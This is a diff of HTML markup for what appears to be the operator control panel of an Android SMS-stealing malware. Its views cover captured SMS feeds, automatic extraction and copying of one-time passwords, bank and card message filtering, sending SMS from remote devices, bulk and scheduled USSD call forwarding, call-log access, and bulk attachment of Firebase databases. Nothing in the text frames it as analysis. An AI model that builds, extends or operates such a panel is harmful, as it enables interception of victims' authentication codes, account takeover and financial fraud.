+  <div class="ni" id="ni-checker" onclick="go('checker')"><svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-2 15l-5-5 1.41-1.41L10 14.17l7.59-7.59L19 8l-9 9z"/></svg><span class="nl">Number Checker</span></div>
+  <div class="ni" id="ni-matrix" onclick="go('matrix')"><svg viewBox="0 0 24 24"><path d="M20 2H4c-1.1 0-2 .9-2 2v16c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zM8 20H4v-4h4v4zm0-6H4v-4h4v4zm0-6H4V4h4v4zm6 12h-4v-4h4v4zm0-6h-4v-4h4v4zm0-6h-4V4h4v4zm6 12h-4v-4h4v4zm0-6h-4v-4h4v4zm0-6h-4V4h4v4z"/></svg><span class="nl">Matrix Check</span></div>
+  <div class="ni" id="ni-numbers" onclick="go('numbers')"><svg viewBox="0 0 24 24"><path d="M15.5 14h-.79l-.28-.27A6.471 6.471 0 0016 9.5 6.5 6.5 0 109.5 16c1.61 0 3.09-.59 4.23-1.57l.27.28v.79l5 4.99L20.49 19z"/></svg><span class="nl">All Numbers</span></div>
+  <div class="ni" id="ni-fresh" onclick="go('fresh')"><svg viewBox="0 0 24 24"><path d="M12 4V1L8 5l4 4V6c3.31 0 6 2.69 6 6 0 1.01-.25 1.97-.7 2.8l1.46 1.46A7.93 7.93 0 0020 12c0-4.42-3.58-8-8-8zm0 14c-3.31 0-6-2.69-6-6 0-1.01.25-1.97.7-2.8L5.24 7.74A7.93 7.93 0 004 12c0 4.42 3.58 8 8 8v3l4-4-4-4v3z"/></svg><span class="nl">Fresh Numbers</span></div>
+
+  <div class="ng">Intelligence</div>
+  <div class="ni" id="ni-analytics" onclick="go('analytics')"><svg viewBox="0 0 24 24"><path d="M5 9.2h3V19H5V9.2zM10.6 5h2.8v14h-2.8V5zm5.6 8H19v6h-2.8v-6z"/></svg><span class="nl">Analytics</span></div>
+  <div class="ni" id="ni-audit" onclick="go('audit')"><svg viewBox="0 0 24 24"><path d="M14 2H6c-1.1 0-2 .9-2 2v16c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V8l-6-6zM6 20V4h7v5h5v11H6z"/></svg><span class="nl">Audit Log</span></div>
+  <div class="ni" id="ni-scheduler" onclick="go('scheduler')"><svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm.5 5H11v6l5.25 3.15.75-1.23-4.5-2.67V7z"/></svg><span class="nl">Scheduler</span></div>
+
+  <div class="ng">Infrastructure</div>
+  <div class="ni" id="ni-firebase" onclick="go('firebase')"><svg viewBox="0 0 24 24"><path d="M5.293 13.4L3.8 4.566l4.7 8.834L5.293 13.4zm7.714-.67l-1.903-3.575L7.9 17.61 13.007 12.73zm3.08-5.33L14.65 2l-5.52 10.4 2.65 2.65 4.5-8.65zM5.9 15l-.6 1.1L12 20.8l5.07-2.87-6.24-1.9L5.9 15z"/></svg><span class="nl">Firebase</span></div>
+  <div class="ni" id="ni-telegram" onclick="go('telegram')"><svg viewBox="0 0 24 24"><path d="M12 0C5.37 0 0 5.37 0 12s5.37 12 12 12 12-5.37 12-12S18.63 0 12 0zm5.94 8.19l-2.02 9.52c-.15.69-.54.86-1.09.54l-3-2.21-1.45 1.4c-.16.16-.3.3-.61.3l.21-3.07 5.49-4.96c.24-.21-.05-.33-.37-.12L6.56 14.09l-2.96-.92c-.64-.2-.65-.64.14-.95l11.56-4.46c.53-.19 1 .13.64.43z"/></svg><span class="nl">Telegram Bot</span></div>
+  <div class="ni" id="ni-settings" onclick="go('settings')"><svg viewBox="0 0 24 24"><path d="M19.14 12.94c.04-.3.06-.61.06-.94 0-.32-.02-.64-.07-.94l2.03-1.58c.18-.14.23-.41.12-.61l-1.92-3.32c-.12-.22-.37-.29-.59-.22l-2.39.96c-.5-.38-1.03-.7-1.62-.94l-.36-2.54c-.04-.24-.24-.41-.48-.41h-3.84c-.24 0-.43.17-.47.41l-.36 2.54c-.59.24-1.13.57-1.62.94l-2.39-.96c-.22-.08-.47 0-.59.22L2.74 8.87c-.12.21-.08.47.12.61l2.03 1.58c-.05.3-.09.63-.09.94s.02.64.07.94l-2.03 1.58c-.18.14-.23.41-.12.61l1.92 3.32c.12.22.37.29.59.22l2.39-.96c.5.38 1.03.7 1.62.94l.36 2.54c.05.24.24.41.48.41h3.84c.24 0 .44-.17.47-.41l.36-2.54c.59-.24 1.13-.56 1.62-.94l2.39.96c.22.08.47 0 .59-.22l1.92-3.32c.12-.22.07-.47-.12-.61l-2.01-1.58zM12 15.6c-1.98 0-3.6-1.62-3.6-3.6s1.62-3.6 3.6-3.6 3.6 1.62 3.6 3.6-1.62 3.6-3.6 3.6z"/></svg><span class="nl">Settings</span></div>
+</div>
+<div class="navfoot">
+  <div class="sysrow" onclick="go('settings')">
+    <div class="dot dg dpulse" id="sys-dot"></div>
+    <span class="systxt" id="sys-ver">PRO X V3</span>
+  </div>
+</div>
+</aside>
+
+<!-- ═══════════════════════════════════════════════════
+     VIEWS
+═══════════════════════════════════════════════════ -->
+<main id="content"><div id="views">
+
+<!-- ── OVERVIEW ──────────────────────────────────── -->
+<div id="view-overview" class="view on">
+  <div class="ph"><div class="ph-l"><div class="ph-title">Command Center</div><div class="ph-sub">Real-time device intelligence · SMS monitoring · Number checker</div></div><div class="ph-r"><button class="btn bo2 bsm" onclick="refresh()">↻</button></div></div>
+  <div class="g4 mb" id="stat-row-1">
+    <div class="st st-b"><div class="sl">Total Checks</div><div class="sv" id="s-chk">—</div><div class="ss" id="s-chk-s"></div></div>
+    <div class="st st-g"><div class="sl">Active Numbers</div><div class="sv" id="s-act">—</div><div class="ss ss-up" id="s-act-s"></div></div>
+    <div class="st st-o"><div class="sl">SMS Captured</div><div class="sv" id="s-sms">—</div><div class="ss" id="s-sms-s"></div></div>
+    <div class="st st-p"><div class="sl">OTP Extracted</div><div class="sv" id="s-otp">—</div><div class="ss" id="s-otp-s"></div></div>
+  </div>
+  <div class="g4 mb">
+    <div class="st st-g"><div class="sl">Online Now</div><div class="sv" style="color:var(--green)" id="s-online">—</div><div class="ss">live devices</div></div>
+    <div class="st st-b"><div class="sl">Fwd Commands</div><div class="sv" id="s-fwd">—</div><div class="ss">all time</div></div>
+    <div class="st st-y"><div class="sl">Bank SMS</div><div class="sv" id="s-bank">—</div><div class="ss" id="s-bank-s"></div></div>
+    <div class="st st-k"><div class="sl">Card SMS</div><div class="sv" id="s-card">—</div><div class="ss">detected</div></div>
+  </div>
+  <div class="card mb" id="ov-perf-hud" style="padding:10px 14px;display:flex;align-items:center;justify-content:space-between;flex-wrap:wrap;gap:10px;border-color:rgba(16,185,129,.25)">
+    <div style="display:flex;align-items:center;gap:8px;font-size:12px;font-weight:700;color:var(--green)">⚡ Engine Telemetry <span class="b bg" id="hud-pool">HTTP Pool: —</span></div>
+    <div style="display:flex;gap:14px;flex-wrap:wrap;font-size:11px;color:var(--tx3)">
+      <span>Delta Seq: <b id="hud-seq" style="color:var(--tx1)">—</b></span>
+      <span>Cached Devices: <b id="hud-devs" style="color:var(--tx1)">—</b></span>
+      <span>Live SSE: <b id="hud-sse" style="color:var(--tx1)">—</b></span>
+      <span>Blocked Providers: <b id="hud-blk" style="color:var(--red)">—</b></span>
+      <span>Fav Accounts: <b id="hud-fav" style="color:var(--amber)">—</b></span>
+    </div>
+  </div>
+  <div class="g2 mb">
+    <div class="card"><div class="ch">Checks/Hour · 24h</div><div id="ov-chart" style="height:88px"><div class="loader"><div class="spin"></div></div></div></div>
+    <div class="card"><div class="ch">Verdict Breakdown</div><div id="ov-donut"><div class="loader"><div class="spin"></div></div></div></div>
+  </div>
+  <div class="g2 mb">
+    <div class="card"><div class="ch">Top Services</div><div id="ov-svcs"></div></div>
+    <div class="card"><div class="ch"><span class="dot dg dpulse"></span> Live Event Stream</div><div id="live-feed" style="max-height:200px;overflow-y:auto"></div></div>
+  </div>
+</div>
+
+<!-- ── DEVICES ────────────────────────────────────── -->
+<div id="view-devices" class="view">
+  <div class="ph"><div class="ph-l"><div class="ph-title">Device Grid</div></div><div class="ph-r">
+    <input class="inp" id="dev-q" placeholder="Filter…" style="max-width:210px" oninput="filterDevices()"/>
+    <div class="tgw" onclick="document.getElementById('tg-dev-online').classList.toggle('on');filterDevices()"><div class="tg" id="tg-dev-online"></div><span class="tg-label">Online only</span></div>
+    <button class="btn bo2 bsm" onclick="loadDevices()">↻</button>
+  </div></div>
+  <div class="ga" id="dev-grid"><div class="loader"><div class="spin"></div><span>Loading…</span></div></div>
+</div>
+
+<!-- ── INVENTORY ──────────────────────────────────── -->
+<div id="view-inventory" class="view">
+  <div class="ph"><div class="ph-l"><div class="ph-title">Inventory</div></div><div class="ph-r">
+    <input class="inp" id="inv-q" placeholder="Search…" style="max-width:200px" oninput="loadInventory()"/>
+    <select class="inp" id="inv-tag" style="max-width:120px" onchange="loadInventory()"><option value="">All tags</option></select>
+    <div class="tgw" onclick="document.getElementById('tg-inv-online').classList.toggle('on');loadInventory()"><div class="tg on" id="tg-inv-online"></div><span class="tg-label">Online</span></div>
+    <button class="btn bo2 bsm" onclick="loadInventory()">↻</button>
+    <button class="btn bo2 bsm" onclick="exp('/api/export/snapshot.json')">↓ Snapshot</button>
+  </div></div>
+  <div class="card"><div class="tbl" id="inv-tbl"><div class="loader"><div class="spin"></div></div></div></div>
+</div>
+
+<!-- ── VERIFIED NUMBERS ───────────────────────────── -->
+<div id="view-verified" class="view">
+  <div class="ph"><div class="ph-l"><div class="ph-title">Verified Numbers</div><div class="ph-sub">Numbers confirmed via PROX-ID PING handshake</div></div><div class="ph-r">
+    <button class="btn bg2 bsm" onclick="triggerPing()">📡 Discover Ping</button>
+    <button class="btn bp2 bsm" onclick="triggerVerifiedSync()">🔄 Force Sync</button>
+    <button class="btn bo2 bsm" onclick="loadVerified()">↻</button>
+  </div></div>
+  <div class="g3 mb">
+    <div class="st st-g"><div class="sl">Verified</div><div class="sv" id="ver-cnt">—</div></div>
+    <div class="st st-b"><div class="sl">SIM 0 (Primary)</div><div class="sv" id="ver-s0">—</div></div>
+    <div class="st st-p"><div class="sl">SIM 1 (Secondary)</div><div class="sv" id="ver-s1">—</div></div>
+  </div>
+  <div class="card"><div class="tbl" id="ver-tbl"><div class="loader"><div class="spin"></div></div></div></div>
+</div>
+
+<!-- ── SMS FEED ───────────────────────────────────── -->
+<div id="view-sms" class="view">
+  <div class="ph"><div class="ph-l"><div class="ph-title">SMS Feed</div><div class="ph-sub">Full message bodies with OTP, bank, card classification</div></div><div class="ph-r">
+    <input class="inp" id="sms-q" placeholder="Filter sender, body, OTP…" style="max-width:200px" oninput="filterSms()"/>
+    <select class="inp" id="sms-dev" style="max-width:160px" onchange="filterSms()"><option value="">All devices</option></select>
+    <select class="inp" id="sms-type" style="max-width:120px" onchange="filterSms()">
+      <option value="">All types</option><option value="otp">OTP only</option>
+      <option value="bank">Bank only</option><option value="card">Card only</option>
+    </select>
+    <select class="inp" id="sms-lim" style="max-width:70px" onchange="loadSms()">
+      <option value="50" selected>50</option><option value="25">25</option><option value="10">10</option>
+    </select>
+    <input class="inp" id="blk-sms-inp" placeholder="Block provider…" style="max-width:135px"/>
+    <button class="btn br2 bsm" onclick="blockProviderFromInput('blk-sms-inp')">🚫 Block</button>
+    <button class="btn bo2 bsm" onclick="loadSms()">↻</button>
+    <button class="btn bo2 bsm" onclick="exp('/api/all-sms?format=csv')">↓ CSV</button>
+  </div></div>
+  <div class="card"><div id="sms-list" style="max-height:640px;overflow-y:auto"><div class="loader"><div class="spin"></div></div></div></div>
+</div>
+
+<!-- ── OTP ───────────────────────────────────────── -->
+<div id="view-otp" class="view">
+  <div class="ph"><div class="ph-l"><div class="ph-title">OTP Extractor</div><div class="ph-sub">Auto-extracted one-time passwords · codes auto-copy when Live Watch active</div></div><div class="ph-r">
+    <button class="btn bo2 bsm" onclick="loadOtp()">↻ Refresh</button>
+    <button class="btn bp2 bsm" onclick="loadLatestOtp()">⚡ Latest OTP</button>
+    <button class="btn bg2 bsm" id="otp-watch-btn" onclick="toggleOtpWatch()">⚡ Live Watch</button>
+    <button class="btn bo2 bsm" onclick="exp('/api/v3/export/sms-full.csv?otp_only=true')">↓ OTP CSV</button>
+  </div></div>
+  <div class="g4 mb">
+    <div class="st st-g"><div class="sl">OTP Count</div><div class="sv" id="otp-cnt">—</div></div>
+    <div class="st st-o"><div class="sl">Today</div><div class="sv" id="otp-today">—</div></div>
+    <div class="st st-b"><div class="sl">Unique Senders</div><div class="sv" id="otp-senders">—</div></div>
+    <div class="st st-p"><div class="sl">OTP Rate</div><div class="sv" id="otp-rate">—</div></div>
+  </div>
+  <!-- Latest OTP highlight -->
+  <div class="card mb" id="otp-latest-box" style="display:none">
+    <div class="ch">⚡ Latest OTP</div>
+    <div id="otp-latest-content"></div>
+  </div>
+  <div class="ph-r mb" style="justify-content:flex-start">
+    <input class="inp" id="otp-q" placeholder="Filter sender, OTP code…" style="max-width:220px" oninput="filterOtp()"/>
+    <select class="inp" id="otp-dev" style="max-width:200px" onchange="filterOtp()"><option value="">All devices</option></select>
+    <input class="inp" id="otp-phone" placeholder="Filter by number…" style="max-width:160px" oninput="filterOtp()"/>
+  </div>
+  <div class="card"><div id="otp-list" style="max-height:560px;overflow-y:auto"><div class="loader"><div class="spin"></div></div></div></div>
+</div>
+
+<!-- ── BANK & CARDS ───────────────────────────────── -->
+<div id="view-bank" class="view">
+  <div class="ph"><div class="ph-l"><div class="ph-title">Bank &amp; Card SMS</div><div class="ph-sub">Financial messages detected by keyword analysis</div></div><div class="ph-r">
+    <button class="btn bo2 bsm" onclick="loadBank()">↻</button>
+    <button class="btn bo2 bsm" onclick="exp('/api/all-sms?format=csv&otp_only=false')">↓ CSV</button>
+  </div></div>
+  <div class="g3 mb">
+    <div class="st st-y"><div class="sl">Bank Transactions</div><div class="sv" id="bank-cnt">—</div></div>
+    <div class="st st-k"><div class="sl">Card Alerts</div><div class="sv" id="card-cnt">—</div></div>
+    <div class="st st-b"><div class="sl">Unique Devices</div><div class="sv" id="bank-dev-cnt">—</div></div>
+  </div>
+  <div class="tabs" id="bank-tabs">
+    <button class="tab on" onclick="switchBankTab('bank')">🏦 Bank SMS</button>
+    <button class="tab" onclick="switchBankTab('card')">💳 Card SMS</button>
+  </div>
+  <div class="card"><div id="bank-list" style="max-height:560px;overflow-y:auto"><div class="loader"><div class="spin"></div></div></div></div>
+</div>
+
+<!-- ── SEND SMS ───────────────────────────────────── -->
+<div id="view-sendsms" class="view">
+  <div class="ph"><div class="ph-title">Send SMS</div></div>
+  <div class="g2">
+    <div class="card"><div class="ch">Compose</div>
+      <div class="fr mb"><div class="fg"><div class="fl">Source Device</div><select class="inp" id="ss-dev"><option value="">Select device…</option></select></div>
+      <div class="fg"><div class="fl">SIM Slot</div><select class="inp" id="ss-sim"><option value="0">Auto</option><option value="1">SIM 1</option><option value="2">SIM 2</option></select></div></div>
+      <div class="fg mb"><div class="fl">To Number</div><input class="inp" type="tel" id="ss-to" placeholder="10-digit recipient"/></div>
+      <div class="fg mb"><div class="fl">Message</div><textarea class="inp" id="ss-body" rows="4" placeholder="Message text…"></textarea></div>
+      <button class="btn bp2" onclick="doSendSms()">📤 Send SMS</button>
+      <div class="cf-out" id="ss-out" style="margin-top:10px">Ready</div>
+    </div>
+    <div class="card"><div class="ch">Session History</div><div id="ss-hist" style="max-height:400px;overflow-y:auto"><div class="empty">No sends this session</div></div></div>
+  </div>
+</div>
+
+<!-- ── CALL FORWARDING ────────────────────────────── -->
+<div id="view-callforward" class="view">
+  <div class="ph"><div class="ph-l"><div class="ph-title">Call Forwarding</div><div class="ph-sub">Route calls via Firebase USSD commands · per-device control</div></div></div>
+  <div class="g2 mb">
+    <div class="cf-box">
+      <div class="ch" style="display:flex;justify-content:space-between;align-items:center"><span>Send Command</span><button class="btn bo2 bxs" onclick="saveCfTemplate()">💾 Save Template</button></div>
+      <div id="cf-tpls" style="display:flex;gap:6px;flex-wrap:wrap;margin-bottom:8px"></div>
+      <div class="fr mb"><div class="fg"><div class="fl">Device</div><select class="inp" id="cf-dev"><option value="">Select device…</option></select></div>
+      <div class="fg"><div class="fl">Action</div><select class="inp" id="cf-action" onchange="toggleCfNum()">
+        <option value="ACTIVATE">Activate Forwarding</option>
+        <option value="DEACTIVATE">Deactivate</option>
+        <option value="CHECK">Check Status</option>
+      </select></div></div>
+      <div class="fr mb"><div class="fg" id="cf-num-wrap"><div class="fl">Forward to Number</div><input class="inp" type="tel" id="cf-num" placeholder="10-digit target"/></div>
+      <div class="fg"><div class="fl">SIM Slot</div><div class="rr"><label class="rl"><input type="radio" name="cfs" value="1" checked> SIM 1</label><label class="rl"><input type="radio" name="cfs" value="2"> SIM 2</label></div></div></div>
+      <div style="display:flex;gap:7px"><button class="btn bp2 bsm" onclick="sendCf()">📤 Send</button><button class="btn bo2 bsm" onclick="loadCfStatus()">↻ Refresh</button></div>
+      <div class="cf-out" id="cf-out">Ready — select device and action</div>
+    </div>
+    <div class="card"><div class="ch">Bulk Forward</div>
+      <div class="fr mb"><div class="fg"><div class="fl">Target Number</div><input class="inp" type="tel" id="bulk-cf-num" placeholder="10-digit"/></div>
+      <div class="fg"><div class="fl">Action</div><select class="inp" id="bulk-cf-act"><option value="ACTIVATE">Activate</option><option value="DEACTIVATE">Deactivate</option></select></div></div>
+      <div id="bulk-info" class="mb" style="font-size:11px;color:var(--tx3)">No devices selected</div>
+      <div style="display:flex;gap:7px"><button class="btn bg2 bsm" onclick="selectOnline()">⚡ Select Online</button><button class="btn bp2 bsm" onclick="sendBulkCf()">📡 Bulk Send</button></div>
+    </div>
+  </div>
+  <div class="card mb"><div class="ch">All Device Forwarding Status</div><div class="tbl" id="cf-status-tbl"><div class="loader"><div class="spin"></div></div></div></div>
+  <div class="card"><div class="ch">Command History</div><div id="cf-hist" style="max-height:220px;overflow-y:auto"></div></div>
+</div>
+
+<!-- ── CALL LOG ───────────────────────────────────── -->
+<div id="view-calllog" class="view">
+  <div class="ph"><div class="ph-title">Call Log</div></div>
+  <div class="fr mb">
+    <div class="fg" style="max-width:280px"><div class="fl">Device</div><select class="inp" id="cl-dev" onchange="loadCallLog()"><option value="">Select device…</option></select></div>
+    <div class="fg" style="max-width:150px"><div class="fl">Type</div><select class="inp" id="cl-type" onchange="filterCallLog()"><option value="">All</option><option>INCOMING</option><option>OUTGOING</option><option>MISSED</option></select></div>
+    <div class="fg" style="max-width:80px"><div class="fl">Limit</div><select class="inp" id="cl-lim"><option>30</option><option>50</option><option>100</option></select></div>
+    <div style="display:flex;align-items:flex-end"><button class="btn bo2 bsm" onclick="loadCallLog()">Load</button></div>
+  </div>
+  <div class="g3 mb">
+    <div class="st st-g"><div class="sl">Incoming</div><div class="sv" id="cl-in">—</div></div>
+    <div class="st st-b"><div class="sl">Outgoing</div><div class="sv" id="cl-out">—</div></div>
+    <div class="st st-r"><div class="sl">Missed</div><div class="sv" id="cl-miss">—</div></div>
+  </div>
+  <div class="card"><div id="cl-list" style="max-height:520px;overflow-y:auto"><div class="empty">Select a device above</div></div></div>
+</div>
+
+<!-- ── CHECKER ────────────────────────────────────── -->
+<div id="view-checker" class="view">
+  <div class="ph"><div class="ph-title">Number Checker</div></div>
+  <div class="g2 mb">
+    <div class="card"><div class="ch">Single Check</div>
+      <div class="fr mb"><div class="fg"><div class="fl">Service</div><select class="inp" id="chk-svc"><option>Loading…</option></select></div>
+      <div class="fg"><div class="fl">Number</div><input class="inp" type="tel" id="chk-num" placeholder="10–15 digit" maxlength="15" onkeydown="if(event.key==='Enter')doCheck()"/></div></div>
+      <div style="display:flex;gap:7px"><button class="btn bp2 bsm" onclick="doCheck()">▶ Check</button><button class="btn bo2 bsm" onclick="doTelecom()">📡 Telecom</button></div>
+      <div class="cf-out" id="chk-out" style="margin-top:10px">Ready</div>
+    </div>
+    <div class="card"><div class="ch">Bulk Check</div>
+      <div class="fg mb"><div class="fl">Service</div><select class="inp" id="bulk-svc"><option>Loading…</option></select></div>
+      <div class="fg mb"><div class="fl">Numbers (one per line)</div><textarea class="inp" id="bulk-nums" rows="5" placeholder="9876543210&#10;8765432109&#10;…"></textarea></div>
+      <div style="display:flex;gap:7px"><button class="btn bp2 bsm" onclick="doBulkCheck()">▶ Bulk Check</button><button class="btn bo2 bsm" onclick="exp('/api/export/checks.csv')">↓ CSV</button></div>
+    </div>
+  </div>
+  <div class="card"><div class="ch">Recent Results</div>
+    <div class="tbl"><table>
+      <thead><tr><th>Service</th><th>Number</th><th>Verdict</th><th>Operator</th><th>Registered</th><th>Cached</th><th>Checked</th></tr></thead>
+      <tbody id="chk-tbody"></tbody>
+    </table></div>
+  </div>
+</div>
+
+<!-- ── MATRIX ─────────────────────────────────────── -->
+<div id="view-matrix" class="view">
+  <div class="ph"><div class="ph-l"><div class="ph-title">Matrix Check</div><div class="ph-sub">Numbers × Services — parallel cross-check with summary</div></div></div>
+  <div class="g2 mb">
+    <div class="card"><div class="ch">Numbers (max 15)</div><textarea class="inp" id="mat-nums" rows="8" placeholder="9876543210&#10;8765432109&#10;…"></textarea></div>
+    <div class="card"><div class="ch">Services</div>
+      <div id="mat-svcs" style="max-height:200px;overflow-y:auto;display:flex;flex-wrap:wrap;gap:5px;margin-bottom:10px"></div>
+      <div class="fr">
+        <button class="btn bo2 bsm" onclick="matAll()">Select All</button>
+        <button class="btn bo2 bsm" onclick="matNone()">Clear</button>
+        <button class="btn bp2 bsm" onclick="runMatrix()">▶ Run Matrix</button>
+      </div>
+    </div>
+  </div>
+  <div class="card"><div class="ch">Matrix Results</div><div id="mat-out"><div class="empty">Configure above and run</div></div></div>
+</div>
+
+<!-- ── ALL NUMBERS ────────────────────────────────── -->
+<div id="view-numbers" class="view">
+  <div class="ph"><div class="ph-title">All Numbers</div></div>
+  <div class="g3 mb">
+    <div class="st st-b"><div class="sl">Total</div><div class="sv" id="num-total">—</div></div>
+    <div class="st st-g"><div class="sl">Verified</div><div class="sv" id="num-verified">—</div></div>
+    <div class="st st-c"><div class="sl">Online Now</div><div class="sv" id="num-online">—</div></div>
+  </div>
+  <div class="card"><div class="fr mb">
+    <input class="inp" id="num-q" placeholder="Filter…" style="max-width:220px" oninput="filterNumbers()"/>
+    <div class="tgw" onclick="document.getElementById('tg-num-ver').classList.toggle('on');filterNumbers()"><div class="tg" id="tg-num-ver"></div><span class="tg-label">Verified only</span></div>
+    <div class="tgw" onclick="document.getElementById('tg-num-op').classList.toggle('on');filterNumbers()"><div class="tg" id="tg-num-op"></div><span class="tg-label">Operator SMS</span></div>
+    <button class="btn bo2 bsm" onclick="loadNumbers()">↻</button>
+    <button class="btn bg2 bsm" onclick="exportNumbers()">↓ CSV</button>
+  </div>
+  <div class="tbl" id="num-tbl"><div class="loader"><div class="spin"></div></div></div></div>
+</div>
+
+<!-- ── FRESH NUMBERS ──────────────────────────────── -->
+<div id="view-fresh" class="view">
+  <div class="ph"><div class="ph-l"><div class="ph-title">Fresh Numbers</div><div class="ph-sub">Numbers with no previous check history — maximum signal value</div></div></div>
+  <div class="fr mb">
+    <div class="fg" style="max-width:220px"><div class="fl">Service</div><select class="inp" id="fresh-svc"></select></div>
+    <div class="fg" style="max-width:80px"><div class="fl">Max</div><select class="inp" id="fresh-max"><option>5</option><option>10</option><option>20</option><option>50</option></select></div>
+    <div class="tgw" style="align-self:flex-end;padding-bottom:1px" onclick="document.getElementById('tg-fresh-on').classList.toggle('on')"><div class="tg on" id="tg-fresh-on"></div><span class="tg-label">Online only</span></div>
+    <div style="display:flex;align-items:flex-end"><button class="btn bp2 bsm" onclick="loadFresh()">▶ Find Fresh</button></div>
+  </div>
+  <div class="card"><div id="fresh-out"><div class="empty">Select service and click Find Fresh</div></div></div>
+</div>
+
+<!-- ── ANALYTICS ──────────────────────────────────── -->
+<div id="view-analytics" class="view">
+  <div class="ph"><div class="ph-title">Analytics</div></div>
+  <div class="g2 mb">
+    <div class="card"><div class="ch">Checks/Hour · 48h</div><div id="an-chart" style="height:110px"><div class="loader"><div class="spin"></div></div></div></div>
+    <div class="card"><div class="ch">Top Services</div><div id="an-svcs"></div></div>
+  </div>
+  <div class="g3 mb">
+    <div class="card"><div class="ch">Verdict Split</div><div id="an-donut"></div></div>
+    <div class="card"><div class="ch">SMS Analytics</div><div id="an-sms"></div></div>
+    <div class="card"><div class="ch">Fwd Stats</div><div id="an-fwd"></div></div>
+  </div>
+  <div class="g2 mb">
+    <div class="card"><div class="ch">Cache &amp; DB</div><div id="an-db" style="max-height:220px;overflow-y:auto"></div></div>
+    <div class="card"><div class="ch">Exports</div>
+      <div style="display:flex;gap:7px;flex-wrap:wrap">
+        <button class="btn bo2 bsm" onclick="exp('/api/export/checks.csv')">↓ Checks CSV</button>
+        <button class="btn bo2 bsm" onclick="exp('/api/export/audit.csv')">↓ Audit CSV</button>
+        <button class="btn bo2 bsm" onclick="exp('/api/export/snapshot.json')">↓ Snapshot JSON</button>
+        <button class="btn bo2 bsm" onclick="exp('/api/all-sms?format=csv')">↓ SMS CSV</button>
+        <button class="btn bo2 bsm" onclick="exp('/api/all-sms?format=csv&otp_only=true')">↓ OTP CSV</button>
+        <button class="btn bo2 bsm" onclick="exp('/api/v3/export/call-forward-log.csv')">↓ CF Log CSV</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ── AUDIT ──────────────────────────────────────── -->
+<div id="view-audit" class="view">
+  <div class="ph"><div class="ph-title">Audit Log</div></div>
+  <div class="card"><div class="fr mb">
+    <input class="inp" id="audit-q" placeholder="Filter action or detail…" style="max-width:240px" oninput="filterAudit()"/>
+    <select class="inp" id="audit-lim" style="max-width:80px" onchange="loadAudit()"><option value="100">100</option><option value="200">200</option><option value="500">500</option></select>
+    <button class="btn bo2 bsm" onclick="loadAudit()">↻</button>
+  </div>
+  <div id="audit-feed" style="max-height:620px;overflow-y:auto"></div></div>
+</div>
+
+<!-- ── SCHEDULER ──────────────────────────────────── -->
+<div id="view-scheduler" class="view">
+  <div class="ph"><div class="ph-l"><div class="ph-title">Command Scheduler</div><div class="ph-sub">Queue forwarding and other commands for future execution</div></div></div>
+  <div class="g2 mb">
+    <div class="card"><div class="ch">New Command</div>
+      <div class="fr mb">
+        <div class="fg"><div class="fl">Device</div><select class="inp" id="sc-dev"><option value="">Select device…</option></select></div>
+        <div class="fg"><div class="fl">Type</div><select class="inp" id="sc-type"><option value="call_forward">Call Forward</option></select></div>
+      </div>
+      <div class="fr mb" id="sc-cf-extra">
+        <div class="fg"><div class="fl">Action</div><select class="inp" id="sc-action"><option value="ACTIVATE">Activate</option><option value="DEACTIVATE">Deactivate</option></select></div>
+        <div class="fg"><div class="fl">Number</div><input class="inp" type="tel" id="sc-num" placeholder="10-digit"/></div>
+        <div class="fg" style="max-width:80px"><div class="fl">SIM</div><select class="inp" id="sc-sim"><option value="1">1</option><option value="2">2</option></select></div>
+      </div>
+      <div class="fg mb"><div class="fl">Run At (local datetime)</div><input class="inp" type="datetime-local" id="sc-run-at"/></div>
+      <div style="display:flex;gap:7px">
+        <button class="btn bp2 bsm" onclick="schedCmd()">⏰ Schedule</button>
+        <button class="btn bg2 bsm" onclick="runDue()">⚡ Run Due Now</button>
+      </div>
+    </div>
+    <div class="card"><div class="ch">Queue</div><div id="sc-list" style="max-height:360px;overflow-y:auto"><div class="loader"><div class="spin"></div></div></div></div>
+  </div>
+</div>
+
+<!-- ── FIREBASE ───────────────────────────────────── -->
+<div id="view-firebase" class="view">
+  <div class="ph"><div class="ph-title">Firebase Accounts</div></div>
+  <div class="card mb"><div class="ch">Add Account</div>
+    <div class="fr">
+      <div class="fg"><div class="fl">Database URL</div><input class="inp" id="fb-url" placeholder="https://project-default-rtdb.firebaseio.com"/></div>
+      <div class="fg"><div class="fl">Auth Secret</div><input class="inp" type="password" id="fb-auth" placeholder="Firebase database secret"/></div>
+      <div style="display:flex;align-items:flex-end"><button class="btn bp2 bsm" onclick="addFb()">+ Add</button></div>
+    </div>
+  </div>
+  <div class="card mb"><div class="ch">⚡ Bulk Firebase Connect (Multiple URLs)</div>
+    <div class="fg mb"><div class="fl">Paste Firebase URLs (one per line or comma-separated)</div><textarea class="inp" id="fb-bulk-urls" rows="3" placeholder="https://app1-default-rtdb.firebaseio.com&#10;https://app2-default-rtdb.firebaseio.com"></textarea></div>
+    <div class="fr">
+      <div class="fg"><div class="fl">Default Auth Key</div><input class="inp" id="fb-bulk-auth" value="123" placeholder="123 or database secret"/></div>
+      <div style="display:flex;align-items:flex-end"><button class="btn bg2 bsm" id="fb-bulk-btn" onclick="addFbBulk()">⚡ Bulk Connect</button></div>
+    </div>
+  </div>
+  <div class="card mb"><div class="ch" style="display:flex;justify-content:space-between;align-items:center"><span>Connected Accounts</span><button class="btn br2 bxs" id="fb-prune-btn" onclick="pruneDeadFb()">🩺 Scan & Prune Dead</button></div><div class="tbl" id="fb-tbl"><div class="loader"><div class="spin"></div></div></div></div>
+  <div class="g2">
+    <div class="card"><div class="ch">Firebase Worker</div>
+      <div style="display:flex;gap:7px;margin-bottom:10px">
+        <button class="btn bp2 bsm" onclick="pollNow()">⚡ Poll Now</button>
+        <button class="btn bo2 bsm" onclick="loadWorker()">↻</button>
+      </div>
+      <div id="fb-worker"></div>
+    </div>
+    <div class="card"><div class="ch">Firebase Broadcast</div>
+      <div class="fg mb"><div class="fl">Node Path</div><input class="inp" id="bc-node" placeholder="omex/All_User/Some/Node"/></div>
+      <div class="fg mb"><div class="fl">Payload JSON</div><textarea class="inp" id="bc-payload" rows="3" placeholder='{"key":"value"}'></textarea></div>
